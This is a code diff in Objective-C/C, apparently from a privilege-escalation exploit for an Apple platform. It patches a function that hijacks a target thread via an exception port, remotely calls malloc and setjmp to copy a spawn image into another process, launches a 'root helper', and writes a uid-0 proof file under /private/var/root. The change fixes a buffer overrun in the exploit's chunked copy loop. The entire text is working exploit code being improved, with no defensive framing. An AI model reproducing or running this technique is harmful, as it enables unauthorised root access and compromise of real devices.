@@ -743,7 +743,7 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     if (!getuidFn || !geteuidFn || !openFn || !writeFn || !closeFn || !mallocFn || !setjmpFn)
         return RCFail(error, 164, @"root proof libc symbols were unavailable");
 
-    enum { RCProofStringCapacity = 0x200, RCProofRegisterCount = 10, RCProofChunkSize = RCProofRegisterCount * sizeof(uint64_t) };
+    enum { RCProofStringCapacity = 0x280, RCProofRegisterCount = 10, RCProofChunkSize = RCProofRegisterCount * sizeof(uint64_t) };
     char strings[RCProofStringCapacity] = {0};
     size_t length = 0, pathOffset = 0, messageOffset = 0;
     const char* path = "/private/var/root/rc_uid0_proof.txt";
@@ -818,12 +818,13 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     size_t envpOff = argvOff + 4 * sizeof(uint64_t);
     size_t pidOff = envpOff + 3 * sizeof(uint64_t);
     size_t spawnBufferSize = pidOff + 16;
-    char* spawnImage = calloc(1, spawnBufferSize);
+    size_t spawnAllocSize = ((spawnBufferSize + RCProofChunkSize - 1) / RCProofChunkSize) * RCProofChunkSize;
+    char* spawnImage = calloc(1, spawnAllocSize);
     if (!spawnImage) return RCFail(error, 183, @"root helper spawn buffer allocation failed");
     uint64_t* argvTable = (uint64_t*)(void*)(spawnImage + argvOff);
     uint64_t* envpTable = (uint64_t*)(void*)(spawnImage + envpOff);
     uint64_t remoteBuffer = 0;
-    arguments[0] = spawnBufferSize;
+    arguments[0] = spawnAllocSize;
     if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &remoteBuffer, error, @"spawn-malloc") || !remoteBuffer) {
         free(spawnImage);
         return NO;
@@ -837,10 +838,10 @@ static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, u
     envpTable[0] = remoteBuffer + env0Off;
     envpTable[1] = remoteBuffer + env1Off;
     envpTable[2] = 0;
-    size_t imageLength = spawnBufferSize;
-    for (size_t offset = 0; offset < imageLength; offset += RCProofChunkSize) {
+    /* Every setjmp chunk writes a full 80 bytes, so copy the rounded allocation. */
+    for (size_t offset = 0; offset < spawnAllocSize; offset += RCProofChunkSize) {
         uint64_t savedRegisters[RCProofRegisterCount] = {0};
-        size_t amount = MIN(sizeof(savedRegisters), imageLength - offset);
+        size_t amount = MIN(sizeof(savedRegisters), spawnAllocSize - offset);
         memcpy(savedRegisters, spawnImage + offset, amount);
         arguments[0] = remoteBuffer + offset;
         if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, RCProofRegisterCount, NULL, error, @"spawn-copy")) {
